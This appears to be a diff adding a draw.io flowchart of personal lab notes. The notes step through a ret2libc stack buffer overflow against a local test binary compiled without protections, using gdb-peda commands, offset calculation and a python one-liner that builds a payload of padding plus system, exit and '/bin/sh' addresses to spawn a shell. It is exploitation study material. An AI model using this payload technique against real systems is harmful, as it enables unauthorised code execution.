@@ -1,0 +1,169 @@
+<mxfile host="Electron" agent="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) draw.io/28.0.4 Chrome/138.0.7204.97 Electron/37.2.1 Safari/537.36" version="28.0.4">
+  <diagram name="Page-1" id="liGUxXbATcmCLbOmmlbV">
+    <mxGraphModel dx="1314" dy="979" grid="1" gridSize="10" guides="1" tooltips="1" connect="1" arrows="1" fold="1" page="1" pageScale="1" pageWidth="850" pageHeight="1100" math="0" shadow="0">
+      <root>
+        <mxCell id="0" />
+        <mxCell id="1" parent="0" />
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-1" value="gdb-peda -q dep" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="210" y="300" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-2" value="checksec" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="210" y="360" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-3" value="disass main" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="210" y="420" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-4" value="b * strcpy address" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="215" y="540" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 40)&quot;)" link="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;\x90&#39; * 268)&quot;)" id="qKgRDaBAPt_ZICGnTdxE-5">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="160" y="600" width="250" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-7" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="660" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-8" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="720" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-9" value="x/wx main address" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="780" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-11" value="p system" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="2170" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-12" value="p exit" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="239.5" y="2230" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-16" value="find &quot;/bin/sh&quot;" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="239.5" y="2290" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-17" value="gcc -fno-stack-protector -no-pie dep.c -o dep" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="130" y="240" width="260" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-18" value="disass vulnerable_function" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="177.5" y="480" width="195" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-19" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="840" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 280)&quot;)" link="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 40)&quot;)" id="qKgRDaBAPt_ZICGnTdxE-20">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="120" y="1080" width="350" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-21" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="225" y="1140" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-22" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="225" y="1190" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-23" value="280 - 12" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="1490" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268)&quot;)" link="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 280)&quot;)" id="qKgRDaBAPt_ZICGnTdxE-24">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="100" y="1550" width="370" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-25" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="1430" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-26" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1620" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-27" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1680" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-28" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1740" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-29" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1800" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268+b&#39;BBBB&#39;+b&#39;CCCC&#39;+b&#39;DDDD&#39;)&quot;)" link="run $(python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268+b&#39;BBBB&#39;+b&#39;CCCC&#39;+b&#39;DDDD&#39;)&quot;)" id="qKgRDaBAPt_ZICGnTdxE-30">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="40" y="1930" width="539" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-31" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="239.5" y="2360" width="120" height="60" as="geometry" />
+        </mxCell>
+        <UserObject label="python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268 + b&#39;\x20\x39\xdd\xb7&#39; + b&#39;\x60\x2d\xdc\xb7&#39; + b&#39;\xaa\xcf\xf3\xb7&#39;)&quot; &gt; payload.bin" link="python3 -c &quot;import sys; sys.stdout.buffer.write(b&#39;A&#39; * 268 + b&#39;\x20\x39\xdd\xb7&#39; + b&#39;\x60\x2d\xdc\xb7&#39; + b&#39;\xaa\xcf\xf3\xb7&#39;)&quot; &gt; payload.bin" id="qKgRDaBAPt_ZICGnTdxE-42">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="-280" y="2600" width="1210" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <UserObject label="gdb --args ./dep &quot;$(cat payload.bin)&quot;" link="gdb --args ./vuln &quot;$(cat payload.bin)&quot;" id="qKgRDaBAPt_ZICGnTdxE-43">
+          <mxCell style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+            <mxGeometry x="175" y="2670" width="210" height="60" as="geometry" />
+          </mxCell>
+        </UserObject>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-44" value="disass main" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="215" y="2740" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-45" value="disass vulnerable_function" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="2810" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-46" value="b * strcpy" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="2880" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-47" value="run" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="2940" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-48" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="225" y="3000" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-49" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="225" y="3040" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-50" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="3100" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-51" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="239.5" y="3160" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-52" value="shell" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="3220" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-53" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="900" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-54" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="960" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-55" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1870" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-56" value="c" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="220" y="1020" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-59" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="1990" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-60" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="2050" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="qKgRDaBAPt_ZICGnTdxE-62" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" parent="1" vertex="1">
+          <mxGeometry x="235" y="2110" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="FFhYANQLBJRJ7Eofs4ey-1" value="ni" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="225" y="1250" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="FFhYANQLBJRJ7Eofs4ey-2" value="x/80wx $esp" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="225" y="1310" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="FFhYANQLBJRJ7Eofs4ey-3" value="p $ebp" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="225" y="1370" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="FFhYANQLBJRJ7Eofs4ey-4" value="open new termianl tab!!" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="220" y="2540" width="120" height="60" as="geometry" />
+        </mxCell>
+        <mxCell id="FFhYANQLBJRJ7Eofs4ey-5" value="quit" style="rounded=0;whiteSpace=wrap;html=1;" vertex="1" parent="1">
+          <mxGeometry x="235" y="2440" width="120" height="60" as="geometry" />
+        </mxCell>
+      </root>
+    </mxGraphModel>
+  </diagram>
+</mxfile>
